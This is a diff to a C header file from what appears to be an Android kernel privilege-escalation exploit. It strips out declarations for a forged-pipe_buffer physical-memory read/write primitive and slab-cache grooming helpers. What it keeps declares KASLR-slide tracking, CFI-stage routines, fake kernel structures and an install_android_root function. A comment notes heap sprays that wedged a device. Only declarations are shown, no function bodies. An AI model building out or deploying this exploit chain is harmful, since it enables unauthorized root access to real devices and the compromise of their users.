@@ -171,17 +171,6 @@ struct mm_ctx {
   int *memfds;
 };
 
-struct user_pipe_buffer {
-  uint64_t page;
-  uint32_t offset;
-  uint32_t len;
-  uint64_t ops;
-  uint32_t flags;
-  uint32_t pad;
-  uint64_t private;
-};
-
-extern pid_t pipe_prepare_child;
 extern uintptr_t page_base;
 extern uintptr_t fake_lock;
 extern uintptr_t fake_w0;
@@ -198,8 +187,6 @@ extern atomic_int cfi_stage_done;
  * the CFI thread retried forever — 9 full KernelSnitch sprays in one process
  * drove load average to 229 and wedged the device. */
 extern atomic_int exploit_abort;
-extern atomic_int pipe_prepare_request;
-extern atomic_int pipe_prepare_done;
 extern ssize_t cfi_write_ret;
 extern ssize_t cfi_read_ret;
 extern ssize_t cfi_read_slot_ret;
@@ -216,46 +203,6 @@ extern int pipe_stage_attempts;
 extern int cfi_dirty_seen;
 extern int cfi_last_step;
 extern int cfi_last_errno;
-extern uint64_t kmalloc_pipe_cache;
-extern uint64_t kmalloc_normal_1k_cache;
-extern uint64_t kmalloc_normal_2k_cache;
-extern uint64_t kmalloc_cgroup_1k_cache;
-extern uint64_t kmalloc_cgroup_2k_cache;
-extern uint64_t candidate_slab_cache;
-extern int pipe_cache_gate_ok;
-extern int pipe_cache_page_index;
-extern int pipe_cache_slot_hit;
-extern uint64_t pipe_page_slab_cache[PIPE_CANDIDATE_PAGES];
-extern uint32_t pipe_page_type[PIPE_CANDIDATE_PAGES];
-extern uintptr_t pipebuf_page_base;
-extern uintptr_t pipebuf_addr;
-extern int pipebuf_pipe_idx;
-extern char physrw_readback[64];
-extern char physrw_after_write[64];
-extern int physrw_read_ok;
-extern int physrw_write_ok;
-extern int pipe_scan_vmemmap;
-extern int pipe_scan_ops;
-extern int pipe_scan_len;
-extern int pipe_probe_found;
-extern uint64_t pipe_probe_page;
-extern uint64_t pipe_probe_ops;
-extern uint64_t pipe_probe_private;
-extern uint32_t pipe_probe_len;
-extern uint32_t pipe_probe_flags;
-extern uint64_t pipe_scan_first_page;
-extern uint64_t pipe_scan_first_ops;
-extern uint64_t pipe_scan_q0;
-extern uint64_t pipe_scan_q1;
-extern uint64_t pipe_scan_q2;
-extern uint64_t pipe_scan_q3;
-extern uint32_t pipe_scan_first_len;
-extern uint32_t pipe_scan_first_flags;
-extern uint64_t physrw_read64_before;
-extern uint64_t physrw_read64_after;
-extern uint64_t physrw_write64_value;
-extern int physrw_read64_ok;
-extern int physrw_write64_ok;
 extern int kaslr_done;
 extern uint64_t kaslr_base;
 extern uint64_t kaslr_slide;
@@ -342,38 +289,10 @@ int repair_fake_fops_llseek(int fd);
 int restore_slide_boot_id(int fd);
 int try_cfi_stage(void);
 
-void init_ctx(struct mm_ctx *ctx, size_t cnt);
-void resize_pipe_slots(int pipefd[2], size_t slots);
-void make_pipe_object(int pipefd[2]);
-void alloc_pipe_object(int pipefd[2]);
-void free_pipe_object(int pipefd[2]);
-void shape_pipe_cache_once(void);
-void shape_pipe_cache(void);
-uintptr_t prepare_pipe_buffer_page_child(void);
-uintptr_t prepare_pipe_buffer_page(void);
-void reset_pipe_attempt(void);
+/* vmemmap.c — sparsemem / vmemmap / struct-page address support. */
 uintptr_t direct_to_page(uintptr_t addr);
 uintptr_t direct_to_head_page(int fd, uintptr_t addr);
 uintptr_t page_to_direct(uintptr_t page);
-uintptr_t pipe_buf_ops_addr(void);
-int pipe_cache_matches(uint64_t slab_cache);
-int pipe_reclaim_cache_gate(int fd);
-int read_pipe_slab(int fd, uintptr_t base, unsigned char *slab);
-int find_pipe_buffer(int fd, uintptr_t base);
-int pipe_phys_read(
-    int fd, int pipefd[2], uintptr_t buf_addr, uintptr_t direct_addr,
-    void *out, size_t len);
-int pipe_phys_write(
-    int fd, int pipefd[2], uintptr_t buf_addr, uintptr_t direct_addr,
-    const void *data, size_t len);
-void forge_pipe_buffers_on_page(
-    int fd, uintptr_t base, uintptr_t direct_addr, size_t len, int for_write);
-int pipe_phys_read_data(int fd, uintptr_t direct_addr, void *out, size_t len);
-int pipe_phys_write_data(
-    int fd, uintptr_t direct_addr, const void *data, size_t len);
-uint64_t pipe_read64(int fd, uintptr_t direct_addr);
-int pipe_write64(int fd, uintptr_t direct_addr, uint64_t value);
-int install_pipe_physrw(int fd);
 
 int install_android_root(int fd);
 
